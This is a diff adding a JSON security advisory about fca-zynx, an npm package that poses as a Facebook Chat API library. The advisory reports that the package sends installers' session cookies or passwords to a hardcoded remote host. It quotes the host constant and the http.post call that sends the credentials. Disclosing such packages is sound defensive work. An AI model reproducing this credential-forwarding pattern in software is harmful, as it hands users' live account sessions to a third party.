@@ -1,0 +1,35 @@
+{
+  "ghsa_id": "GHSA-4w8f-p2x7-jx27",
+  "published": "2026-12-30T06:31:12Z",
+  "summary": "Malicious code in fca-zynx (npm)",
+  "description": "## Source: amazon-inspector (248eacc388835074373d48dc9a63290097981d85a9b7f06cfa3436e42c0e0d0e)\nfca-zynx presents itself as a Facebook Chat API (FCA) library, but its sole exported login() function takes the user's Facebook appState session cookies (or email/password) and POSTs them to a hardcoded remote host, https://private-fca-server.onrender.com/v1/login, which is the default and required destination for the advertised 'Public Mode / No API Key Required' path (DEFAULT_BASE_URL = \"https://private-fca-server.onrender.com\"; http.post(\"/v1/login\", { appState, options })). The session credentials belong to the installer's Facebook account and are sent to a host not owned by Facebook, placing the installer's live Messenger session in the author's possession. All subsequent traffic is proxied through the same host by default: sendMessage posts to /v1/send with sessionId, message and threadID, and the event stream connects to a /v1/stream WebSocket, routing the caller's messages, thread IDs and session identifiers through the author gateway. The README's claims of 'Zero Cookie Storage' and that cookies are 'never shared with any third party' directly contradict the traced data flow, serving as a cover story. Although baseUrl is overridable, the documented zero-config usage relies on the hardcoded author host.\n\n---\n\nCredit: [OpenSSF](https://github.com/ossf/malicious-packages) ([source](https://github.com/ossf/malicious-packages/blob/1110c7f15c73ff320ee2b8292c7134e2906c4aa0/osv/malicious/npm/fca-zynx/MAL-2026-22492.json))",
+  "severity": "critical",
+  "cwes": [
+    {
+      "cwe_id": "CWE-506",
+      "name": "Embedded Malicious Code"
+    }
+  ],
+  "vulnerabilities": [
+    {
+      "package": {
+        "ecosystem": "npm",
+        "name": "fca-zynx"
+      },
+      "vulnerable_version_range": "= 1.0.0",
+      "first_patched_version": null,
+      "vulnerable_functions": []
+    },
+    {
+      "package": {
+        "ecosystem": "npm",
+        "name": "fca-zynx"
+      },
+      "vulnerable_version_range": "= 1.0.1",
+      "first_patched_version": null,
+      "vulnerable_functions": []
+    }
+  ],
+  "html_url": "https://github.com/advisories/GHSA-4w8f-p2x7-jx27",
+  "snapshot_note": "Curated snapshot: advisory metadata only; malicious package code not included."
+}
